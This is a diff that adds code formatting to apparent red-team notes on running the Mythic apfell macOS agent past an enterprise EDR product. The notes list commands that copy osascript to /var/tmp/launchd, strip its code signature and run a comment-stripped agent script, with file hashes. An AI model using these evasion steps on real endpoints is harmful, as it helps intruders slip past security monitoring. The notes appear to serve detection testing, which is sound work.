@@ -3,7 +3,7 @@
 Ran unmodified [apfell](https://github.com/MythicAgents/apfell) in endpoint, blocked by Enterprise EDR Solution 2.
 
 
-osascript index.js
+`osascript index.js`
 Hashes:
 
 89a06666173b1acac37c00e99e7e287bfb029622c1f22206ecef3d8571097fb1 index.js
@@ -11,9 +11,9 @@ Hashes:
 
 Moved osascript binary (and removed signature because of  AMFI), reran the same apfell script. 
 
-cp /usr/bin/osascript /var/tmp/launchd
+`cp /usr/bin/osascript /var/tmp/launchd
 codesign --remove-signature /var/tmp/launchd
-/var/tmp/launchd index.js
+/var/tmp/launchd index.js`
 
 Hashes:
 
@@ -21,10 +21,10 @@ Hashes:
 
 Removed all the comments from the apfell script, reran with an osascript binary downloaded from Slack (an attacker could have sent a zip with apfell and the osascript binary).
 
-sed -i '' -e 's/^\/\/.*$//g' index.js
+`sed -i '' -e 's/^\/\/.*$//g' index.js`
 
 
-./osa index_nocom.js
+`./osa index_nocom.js`
 Hashes:
 
 b4c8c8cad1916c3f999dfd042c2893f7851e5a713022a5e2f52b28f3ce59248d  index_nocom.js
